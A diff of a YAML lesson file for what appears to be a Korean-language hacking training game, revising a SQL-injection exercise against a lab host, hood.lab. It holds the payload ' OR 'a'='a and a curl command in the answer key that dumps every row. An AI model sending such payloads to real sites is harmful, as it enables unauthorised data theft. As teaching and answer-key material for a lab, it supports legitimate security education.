@@ -4,7 +4,7 @@ minutes: 5
 briefing: |
   Web에서 봤지? 이 검색창은 네가 친 글자를 SQL 문장의 `WHERE` 뒤에 끼운다. `curl -i 'hood.lab/search?q=latte'`
   그럼 질문이다, 애송이. 검색어로 작은따옴표 `'` 하나를 보내면 어떻게 될까?
-  작은따옴표를 보낼 때는 주소를 큰따옴표로 감싸라. `curl "hood.lab/search?q=..."`
+  `'`는 큰따옴표로 감싸라. 빈칸은 주소에 못 넣으니(요청 줄 `GET 주소 HTTP/1.1`이 빈칸으로 칸을 나눈다) `curl -G --data-urlencode "q=검색어" 주소`에 맡겨라.
 user: rookie
 cwd: /home/rookie
 groups:
@@ -62,9 +62,9 @@ goals:
         secret blend | 99000
     hint:
       direction: "따옴표로 글자 값을 **먼저 닫아 버리면** 그 뒤는 SQL이다. 거기에 언제나 참인 조건을 `OR`로 붙여라. 문장 끝에는 서버의 `'`가 하나 남는다는 것도 잊지 말고."
-      command: "`q=' OR 'a'='a`를 보내면 문장은 `name = '' OR 'a'='a'`가 된다."
+      command: '`q='' OR ''a''=''a`면 문장은 `name = '''' OR ''a''=''a''`가 된다. 빈칸이 있으니 `curl -G --data-urlencode "q=…" 주소` 꼴로 보낸다(`%20`으로 바꿔 적어도 된다).'
       answer:
-        - curl "hood.lab/search?q=' OR 'a'='a" > ~/all.txt
+        - curl -G --data-urlencode "q=' OR 'a'='a" hood.lab/search > ~/all.txt
 mistakes:
   - {
       command: "curl",
@@ -83,7 +83,7 @@ success:
 cards:
   - id: sql-quote
     title: "따옴표 하나"
-    command: "?q=' OR 'a'='a"
+    command: "q=' OR 'a'='a"
     figure:
       - { text: "name = '", label: "서버가 연 따옴표" }
       - { text: "'", label: "내가 닫은 따옴표", accent: true }
